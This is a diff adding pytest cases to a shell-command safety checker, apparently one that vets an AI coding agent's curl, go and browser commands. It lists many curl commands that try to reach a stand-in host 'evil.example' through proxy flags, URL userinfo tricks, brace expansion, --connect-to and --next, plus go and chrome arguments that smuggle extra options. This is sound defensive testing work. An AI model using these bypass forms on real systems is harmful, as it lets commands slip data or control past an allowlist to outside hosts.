@@ -512,6 +512,44 @@ class TestCurl:
         monkeypatch.setenv("SAFE_COMPOUNDS_DISABLE_AI", "1")
         assert is_curl_safe('curl -X POST https://other.com/x') is False
 
+    @pytest.mark.parametrize("cmd", [
+        'curl -s -X PUT "localhost:9231/json/new?about:blank"',
+        "curl -XDELETE 127.0.0.1:3000/items/1",
+        "curl -sS -m 5 -H 'Content-Type: application/json' -d '{\"a\":1}' http://localhost:3000/x",
+        "curl --request POST --url http://localhost/x -o .tmp/out.json",
+        "curl -X POST mycorp.example/x",
+        "curl -X POST https://API.MyCorp.example:443/x -d see=https://evil.example",
+    ])
+    def test_write_to_trusted_targets(self, cmd, monkeypatch):
+        set_config(curl_domains=["mycorp.example"])
+        monkeypatch.setenv("SAFE_COMPOUNDS_DISABLE_AI", "1")
+        assert is_curl_safe(cmd) is True
+
+    @pytest.mark.parametrize("cmd", [
+        'curl -X POST https://evil.example/api -d "see http://localhost/"',
+        "curl -X POST https://evil.example -H 'Referer: http://localhost/'",
+        "curl -X DELETE http://localhost:1/x https://evil.example/1",
+        "curl -X DELETE http://localhost:1/x evil.example",
+        "curl -X DELETE http://localhost/ --url https://evil.example/1",
+        "curl -X DELETE --head https://evil.example http://localhost/",
+        "curl -X POST http://localhost@evil.example/ -d a=1",
+        "curl -X POST https://mycorp.example.evil.example/x",
+        "curl -X POST https://notmycorp.example/x",
+        "curl -X POST ftp://localhost/x",
+        "curl -X POST http://{localhost,evil.example}/",
+        "curl -X POST http://localhost/ -d {a,https://evil.example}",
+        "curl -X POST http://localhost/ -x http://evil.example:8 -d a=1",
+        "curl -X POST http://localhost/ --proxy http://evil.example:8",
+        "curl -X POST http://localhost/ --connect-to localhost:80:evil.example:80",
+        "curl -X POST http://localhost/ -K cfg",
+        "curl -X POST http://localhost/ --next https://evil.example/",
+        "curl -X POST",
+    ])
+    def test_write_reaching_elsewhere(self, cmd, monkeypatch):
+        set_config(curl_domains=["mycorp.example"])
+        monkeypatch.setenv("SAFE_COMPOUNDS_DISABLE_AI", "1")
+        assert is_curl_safe(cmd) is False
+
 
 class TestCurlAiJudge:
     SEARCH = "curl -s -X POST https://api.jobs.example/search/ -H 'Content-Type: application/json' -d '{\"q\":1}'"
@@ -1624,6 +1662,14 @@ class TestWorktreeTmpIsTrusted:
             assert paths.is_in_trusted_script_dir(str(_scratch(wt))) is True, wt
             assert paths.is_in_trusted_script_dir(str(_scratch(wt / 'src'))) is False, wt
 
+    def test_program_in_worktree_tmp_is_trusted(self, tmp_path):
+        main = self._main(tmp_path)
+        _scratch(self._worktree(main, main / '.claude' / 'worktrees' / 'a'), 'go.exe')
+        program = '.claude/worktrees/a/.tmp/go.exe'
+        assert paths.is_tmp_program(f'{program} version') is True
+        _git('-C', main / '.claude' / 'worktrees' / 'a', 'add', '-f', '.tmp/go.exe')
+        assert paths.is_tmp_program(f'{program} version') is False
+
     def test_msys_path_is_trusted(self, tmp_path):
         main = self._main(tmp_path)
         script = str(_scratch(self._worktree(main, main / '.worktrees' / 'a'))).replace('\\', '/')
@@ -1933,6 +1979,37 @@ class TestInterpreterRunsOnlyCheckedCode(object):
         assert is_segment_trusted(f'python "{(repo / "tracked.py").as_posix()}"', set()) is True
         assert is_segment_trusted(f'node "{(repo / "tracked.js").as_posix()}"', set()) is True
         assert is_segment_trusted(f'python "{(repo / "scratch.py").as_posix()}"', set()) is False
+
+    def test_go_test_and_vet_run_in_a_repo_with_every_go_file_tracked(self, cwd, tmp_path, monkeypatch):
+        import subprocess
+        monkeypatch.setenv('USERPROFILE', str(tmp_path / "home"))
+        repo = tmp_path / "home" / "Dev" / "other-repo"
+        (repo / "pkg").mkdir(parents=True)
+        (repo / "main_test.go").write_text("package x", encoding="utf-8")
+        git = ['git', '-C', str(repo)]
+        subprocess.run([*git, 'init', '-q'], check=True)
+        subprocess.run([*git, 'add', '.'], check=True)
+        d = repo.as_posix()
+        for seg in (f'go -C "{d}" test -race ./...', f'go -C "{d}" vet ./...',
+                    f'go -C {d} test -v -count=1 -run "TestA|TestB" -timeout 30s ./pkg/...'):
+            assert is_segment_trusted(seg, set()) is True, seg
+        for seg in (f'go -C "{d}" test -exec /tmp/x ./...', f'go -C "{d}" test -o out ./...',
+                    f'go -C "{d}" test -coverprofile=c.out ./...', f'go -C "{d}" test ../elsewhere',
+                    f'go -C "{d}" test example.com/mod/pkg', f'go -C "{d}" test ...',
+                    f'go -C "{d}" test ./... -args -x', f'go -C "{d}" run .',
+                    f'go -C "{(tmp_path / "elsewhere").as_posix()}" test ./...'):
+            assert is_segment_trusted(seg, set()) is False, seg
+        for name in ('scratch_test.go', 'go.work', 'pkg/shim.s'):
+            (repo / name).write_text("package x", encoding="utf-8")
+            assert is_segment_trusted(f'go -C "{d}/pkg" test .', set()) is False, name
+            (repo / name).unlink()
+        subprocess.run(['git', 'init', '-q', str(repo / "nested")], check=True)
+        assert is_segment_trusted(f'go -C "{d}" test ./...', set()) is False
+
+    def test_browser_url_with_a_variable_is_not_approved(self, cwd, monkeypatch):
+        monkeypatch.setenv('SC_SPLITS', ' --remote-debugging-port=9222')
+        assert is_segment_trusted('chrome https://example.com/', set()) is True
+        assert is_segment_trusted('chrome https://example.com/$SC_SPLITS', set()) is False
 
     @pytest.mark.parametrize('planted', ['py_compile.py', 'argparse.pyc', 'traceback/__init__.py'])
     def test_py_compile_prompts_when_cwd_shadows_the_stdlib(self, cwd, planted):
